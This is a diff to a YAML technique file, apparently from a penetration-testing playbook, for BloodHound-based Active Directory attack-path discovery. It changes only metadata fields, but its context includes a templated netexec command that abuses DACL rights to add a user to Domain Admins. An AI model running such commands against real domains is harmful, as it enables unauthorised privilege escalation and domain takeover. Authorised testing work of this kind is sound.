@@ -1,5 +1,6 @@
 id: bloodhound
 title: BloodHound Analysis & Attack Path Discovery
+kind: service
 category: ad
 description: Collect Active Directory relationship data using SharpHound or bloodhound-python, execute high-value Cypher queries to find shortest paths to Domain Admin, and abuse ACL relationships.
 triggers:
@@ -77,7 +78,7 @@ techniques:
       - analysis
   - id: bloodhound-genericall-abuse
     title: Abuse GenericAll / GenericWrite on Target User or Group
-    phase: exploitation
+    phase: foothold
     purpose: Leverage full control (GenericAll) or WriteDacl permissions on an AD object to reset password, grant rights, or add user to Domain Admins.
     commands:
       - cmd: netexec smb {{TARGET}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -d '{{DOMAIN|corp.local}}' -M dacl -o ACTION=add-member TARGET_GROUP='Domain Admins' USER='{{USERNAME}}'
